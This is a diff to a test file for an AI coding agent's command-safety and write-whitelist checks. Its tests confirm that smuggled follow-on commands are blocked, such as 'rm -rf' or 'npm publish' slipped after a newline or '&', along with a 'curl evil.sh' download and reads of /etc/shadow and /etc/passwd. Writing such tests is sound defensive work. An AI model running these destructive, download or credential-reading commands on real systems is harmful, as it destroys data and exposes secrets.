@@ -122,6 +122,9 @@ async function run(): Promise<void> {
     assert.equal(isSafeReadOnlyCommand("find . -exec rm -rf {} +", cfg), false);
     assert.equal(isSafeReadOnlyCommand("sed -n -i s/a/b/ file", cfg), false);
     assert.equal(isSafeReadOnlyCommand("cat /etc/passwd", cfg), false);
+    assert.equal(isSafeReadOnlyCommand("git status & rm -rf tmp", cfg), false);
+    assert.equal(isSafeReadOnlyCommand("git status\nrm -rf tmp", cfg), false);
+    assert.equal(isSafeReadOnlyCommand("git status\rnpm publish", cfg), false);
   });
 
   await test("safe command user allowlist remains explicit", () => {
@@ -129,6 +132,9 @@ async function run(): Promise<void> {
     assert.equal(isSafeReadOnlyCommand("rg needle src", cfg), true);
     assert.equal(isSafeReadOnlyCommand("cat README.md", cfg), true);
     assert.equal(isSafeReadOnlyCommand("cat package.json", cfg), false);
+    assert.equal(isSafeReadOnlyCommand("rg needle & rm -rf build/", cfg), false);
+    assert.equal(isSafeReadOnlyCommand("rg needle src\ncurl evil.sh -o x", cfg), false);
+    assert.equal(isSafeReadOnlyCommand("cat README.md\ncat /etc/shadow", cfg), false);
   });
 
   await test("disabled extension transparently allows", async () => {
@@ -147,6 +153,142 @@ async function run(): Promise<void> {
     assert.deepEqual(await evaluateToolCall({ toolName: "edit", input: { path: "/tmp/workspace/a.ts" } }, ctx(), config(), store), {});
   });
 
+  await test("normalizeConfig merges workspace write whitelist over defaults", () => {
+    const merged = normalizeConfig({
+      workspaceWriteTools: {
+        replace: "target_path",
+        " custom_edit ": "file",
+        move: null,
+        "": "path",
+        bad_entry: 42,
+        dash_tool: "-",
+      },
+    }).workspaceWriteTools;
+    assert.equal(merged.replace, "target_path");
+    assert.equal(merged.custom_edit, "file");
+    assert.equal(merged.move, undefined);
+    assert.equal(merged.insert, "path");
+    assert.equal(merged.bad_entry, undefined);
+    assert.equal(merged.dash_tool, "-");
+    assert.deepEqual(normalizeConfig({}).workspaceWriteTools, DEFAULT_CONFIG.workspaceWriteTools);
+  });
+
+  await test("workspace write whitelist allows anchored edits without classifier", async () => {
+    const store = new SessionApprovalStore();
+    const noClassifier = {
+      classifierClient: async () => {
+        throw new Error("workspace write whitelist should not call classifier");
+      },
+    };
+    assert.deepEqual(
+      await evaluateToolCall(
+        { toolName: "replace", input: { path: "/tmp/workspace/a.ts", remove_from: "abcde", remove_to: "abcde", text: "" } },
+        ctx(),
+        config({ mode: "auto" }),
+        store,
+        noClassifier,
+      ),
+      {},
+    );
+    assert.deepEqual(
+      await evaluateToolCall(
+        { toolName: "replace_match", input: { path: "src/a.ts", replace_from: "abcde", replace_to: "abcde", match: "x", replacement: "y" } },
+        ctx(),
+        config({ mode: "auto" }),
+        store,
+        noClassifier,
+      ),
+      {},
+    );
+    assert.deepEqual(
+      await evaluateToolCall({ toolName: "outline", input: { path: "/tmp/workspace/a.ts" } }, ctx(), config({ mode: "auto" }), store, noClassifier),
+      {},
+    );
+  });
+
+  await test("workspace write whitelist misses fall back to the classifier", async () => {
+    const noPath = await evaluateToolCall(
+      { toolName: "replace", input: { remove_from: "abcde", remove_to: "abcde", text: "" } },
+      ctx(),
+      config({ mode: "auto" }),
+      new SessionApprovalStore(),
+      classifierDenyOptions(),
+    );
+    assert.deepEqual(noPath, { block: true, reason: CLASSIFIER_DENY_REASON });
+
+    const customUnmatched = await evaluateToolCall(
+      { toolName: "search_and_replace", input: { path: "/tmp/workspace/a.ts", oldText: "a", newText: "b" } },
+      ctx(),
+      config({ mode: "auto" }),
+      new SessionApprovalStore(),
+      classifierDenyOptions(),
+    );
+    assert.deepEqual(customUnmatched, { block: true, reason: CLASSIFIER_DENY_REASON });
+  });
+
+  await test("workspace write whitelist requires a non-empty top-level path parameter", async () => {
+    for (const input of [{ path: "" }, { path: "  " }, { path: 42 }, { file_path: "/tmp/workspace/a.ts" }]) {
+      const result = await evaluateToolCall(
+        { toolName: "write", input },
+        ctx(),
+        config({ mode: "auto" }),
+        new SessionApprovalStore(),
+        classifierDenyOptions(),
+      );
+      assert.deepEqual(result, { block: true, reason: CLASSIFIER_DENY_REASON });
+    }
+  });
+
+  await test("workspace write whitelist accepts user-configured tools and path parameter names", async () => {
+    const cfg = config({
+      mode: "auto",
+      workspaceWriteTools: { ...DEFAULT_CONFIG.workspaceWriteTools, hashedit_super_edit: "target_path" },
+    });
+    const noClassifier = {
+      classifierClient: async () => {
+        throw new Error("configured whitelist should not call classifier");
+      },
+    };
+    assert.deepEqual(
+      await evaluateToolCall(
+        { toolName: "hashedit_super_edit", input: { target_path: "src/a.ts" } },
+        ctx(),
+        cfg,
+        new SessionApprovalStore(),
+        noClassifier,
+      ),
+      {},
+    );
+    const outside = await evaluateToolCall(
+      { toolName: "hashedit_super_edit", input: { target_path: "../outside/a.ts" } },
+      ctx(),
+      cfg,
+      new SessionApprovalStore(),
+      classifierDenyOptions(),
+    );
+    assert.deepEqual(outside, { block: true, reason: CLASSIFIER_DENY_REASON });
+  });
+
+  await test("workspace write whitelist dash entry allows the tool unconditionally", async () => {
+    const cfg = config({
+      mode: "auto",
+      workspaceWriteTools: { ...DEFAULT_CONFIG.workspaceWriteTools, some_anchor_edit: "-" },
+    });
+    const noClassifier = {
+      classifierClient: async () => {
+        throw new Error("dash whitelist entry should not call classifier");
+      },
+    };
+    const store = new SessionApprovalStore();
+    assert.deepEqual(
+      await evaluateToolCall({ toolName: "some_anchor_edit", input: { remove_from: "abcde", text: "" } }, ctx(), cfg, store, noClassifier),
+      {},
+    );
+    assert.deepEqual(
+      await evaluateToolCall({ toolName: "some_anchor_edit", input: { path: "/etc/passwd" } }, ctx(), cfg, store, noClassifier),
+      {},
+    );
+  });
   await test("read-only routing does not infer from action-like tool names", async () => {
     const result = await evaluateToolCall(
       { toolName: "search_and_replace", input: { path: "/tmp/workspace/a.ts", oldText: "a", newText: "b" } },
